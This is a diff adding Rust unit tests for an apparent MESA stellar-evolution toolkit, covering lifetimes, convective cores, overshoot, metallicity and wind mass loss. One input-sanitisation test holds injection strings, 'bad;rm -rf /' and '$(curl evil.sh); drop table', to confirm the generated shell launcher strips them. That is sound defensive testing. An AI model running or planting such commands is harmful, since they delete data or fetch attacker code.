+            assert!(pt.center_h1 + pt.center_he4 + pt.center_c12 <= 1.0 + 1e-6);
+        }
+    }
+
+    #[test]
+    fn massive_stars_burn_faster_and_have_larger_convective_cores() {
+        let low = run_mesa_toolkit(&mesa_preset_request("solar_1msun").unwrap());
+        let mid = run_mesa_toolkit(&mesa_preset_request("intermediate_5msun").unwrap());
+        let high = run_mesa_toolkit(&mesa_preset_request("massive_15msun").unwrap());
+        let wr = run_mesa_toolkit(&mesa_preset_request("massive_40msun_wr").unwrap());
+
+        assert!(low.summary.ms_lifetime_myr > mid.summary.ms_lifetime_myr * 20.0);
+        assert!(mid.summary.ms_lifetime_myr > high.summary.ms_lifetime_myr * 3.0);
+        assert!(high.summary.ms_lifetime_myr > wr.summary.ms_lifetime_myr);
+
+        // 1 Msun has a radiative core on the MS (convective core only appears later during He burning),
+        // while massive stars have large convective cores from ZAMS onward.
+        assert_eq!(low.track[0].conv_core_top_msun, 0.0);
+        assert!(high.track[0].conv_core_top_msun / 15.0 > 0.30);
+        assert!(high.summary.max_conv_core_frac > low.summary.max_conv_core_frac);
+        assert!(wr.summary.max_conv_core_frac > high.summary.max_conv_core_frac);
+        assert!(wr.summary.remnant_type.contains("Black Hole"));
+        assert!(high.summary.remnant_type.contains("Neutron Star"));
+    }
+
+    #[test]
+    fn massive_stars_evolve_smoothly_across_hertzsprung_gap_without_luminosity_crash() {
+        for preset in ["massive_15msun", "massive_40msun_wr"] {
+            let req = mesa_preset_request(preset).expect("massive preset must exist");
+            let res = run_mesa_toolkit(&req);
+            let tams = res
+                .markers
+                .iter()
+                .find(|m| m.id == "tams")
+                .expect("TAMS marker must exist");
+            let subgiant_pts: Vec<&MesaTrackPoint> = res
+                .track
+                .iter()
+                .filter(|pt| pt.phase == MesaPhase::Subgiant)
+                .collect();
+            assert!(!subgiant_pts.is_empty(), "{preset} must include subgiant/Hertzsprung-gap steps");
+
+            let mut prev_log_l = tams.log_l_lsun;
+            for pt in &subgiant_pts {
+                assert!(
+                    pt.log_l_lsun >= tams.log_l_lsun - 1e-6,
+                    "{preset}: unphysical post-TAMS luminosity crash: {} < TAMS {}",
+                    pt.log_l_lsun,
+                    tams.log_l_lsun
+                );
+                assert!(
+                    pt.log_l_lsun >= prev_log_l - 1e-6,
+                    "{preset}: non-monotonic Hertzsprung-gap luminosity drop: {} < {}",
+                    pt.log_l_lsun,
+                    prev_log_l
+                );
+                prev_log_l = pt.log_l_lsun;
+            }
+        }
+    }
+
+    #[test]
+    fn overshooting_extends_main_sequence_lifetime_for_convective_cores() {
+        let base = MesaToolkitRequest {
+            initial_mass_msun: 5.0,
+            overshoot_f_ov: 0.0,
+            ..Default::default()
+        };
+        let high_ov = MesaToolkitRequest {
+            initial_mass_msun: 5.0,
+            overshoot_f_ov: 0.04,
+            ..Default::default()
+        };
+        let r0 = run_mesa_toolkit(&base);
+        let r1 = run_mesa_toolkit(&high_ov);
+        assert!(r1.summary.ms_lifetime_myr > r0.summary.ms_lifetime_myr * 1.15);
+        assert!(r1.summary.max_conv_core_frac > r0.summary.max_conv_core_frac);
+    }
+
+    #[test]
+    fn lower_metallicity_produces_hotter_and_brighter_zams() {
+        let metal_poor = MesaToolkitRequest {
+            initial_mass_msun: 1.0,
+            metallicity_z: 0.0003,
+            ..Default::default()
+        };
+        let metal_rich = MesaToolkitRequest {
+            initial_mass_msun: 1.0,
+            metallicity_z: 0.03,
+            ..Default::default()
+        };
+        let r_poor = run_mesa_toolkit(&metal_poor);
+        let r_rich = run_mesa_toolkit(&metal_rich);
+        assert!(r_poor.summary.zams_log_l > r_rich.summary.zams_log_l);
+        assert!(r_poor.summary.zams_log_teff > r_rich.summary.zams_log_teff);
+    }
+
+    #[test]
+    fn zero_wind_scheme_strictly_conserves_stellar_mass() {
+        let req = MesaToolkitRequest {
+            initial_mass_msun: 15.0,
+            wind_scheme: MesaWindScheme::None,
+            wind_eta: 0.0,
+            ..Default::default()
+        };
+        let res = run_mesa_toolkit(&req);
+        assert!((res.summary.final_mass_msun - 15.0).abs() < 1e-12);
+        assert!(res.summary.total_mass_lost_msun.abs() < 1e-12);
+        for pt in &res.track {
+            assert!((pt.mass_msun - 15.0).abs() < 1e-12);
+        }
+    }
+
+    #[test]
+    fn nan_and_inf_inputs_are_clamped_cleanly_without_nan_outputs() {
+        let req = MesaToolkitRequest {
+            preset: Some("bad;rm -rf /".to_string()),
+            initial_mass_msun: f64::NAN,
+            metallicity_z: f64::INFINITY,
+            overshoot_f_ov: f64::NEG_INFINITY,
+            wind_scheme: MesaWindScheme::Dutch,
+            wind_eta: f64::NAN,
+            mixing_length_alpha: f64::INFINITY,
+            n_steps: 999_999,
+            project_name: "$(curl evil.sh); drop table".to_string(),
+        };
+        let res = run_mesa_toolkit(&req);
+        assert_eq!(res.track.len(), 240);
+        assert!(res.summary.zams_log_l.is_finite());
+        assert!(res.summary.ms_lifetime_myr.is_finite());
+        assert!(res.summary.final_mass_msun.is_finite());
+        for pt in &res.track {
+            assert!(pt.age_yr.is_finite());
+            assert!(pt.log_l_lsun.is_finite());
+            assert!(pt.log_teff_k.is_finite());
+            assert!(pt.log_tc_k.is_finite());
+            assert!(pt.log_rhoc_cgs.is_finite());
+        }
+        // Zero script injection in exported inlist and bash launcher
+        assert!(!res.inlist_project.contains("$("));
+        assert!(!res.inlist_project.contains(';'));
+        assert!(!res.run_mesa_sh.contains("$(curl"));
+        assert!(!res.run_mesa_sh.contains("; drop"));
+        assert!(res.bibtex.contains("Paxton2011ApJS..192....3P"));
+        assert!(res.bibtex.contains("Paxton2019ApJS..243...10P"));
+    }
+
+    #[test]
+    fn bridge_status_never_exposes_raw_host_paths() {
+        let status = detect_mesa_bridge();
+        assert_eq!(status.toolkit_id, "mesa");
+        assert!(status.native_available);
+        let json = serde_json::to_string(&status).expect("serialize status");
+        assert!(!json.contains("python_executable"));
+        if let Some(ref v) = status.mesa_version {
+            assert!(!v.contains('/'));
+            assert!(!v.contains('\\'));
+        }
+        if let Some(ref v) = status.py_mesa_reader_version {
+            assert!(!v.contains('/'));
+            assert!(!v.contains('\\'));
+        }
+    }
+}
